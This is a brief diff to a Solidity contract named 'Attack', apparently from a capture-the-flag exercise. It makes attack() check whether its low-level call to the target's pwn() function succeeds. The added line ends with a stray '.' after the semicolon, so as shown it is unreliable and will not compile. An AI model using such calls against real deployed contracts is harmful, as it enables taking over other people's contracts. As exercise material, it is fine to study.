@@ -11,6 +11,7 @@ contract Attack {
     }
 
     function attack() public {
-        hackMe.call(abi.encodeWithSignature("pwn()"));
+        (bool success,) = hackMe.call(abi.encodeWithSignature("pwn()"));.
+        require(success, "Call failed");
     }
 }
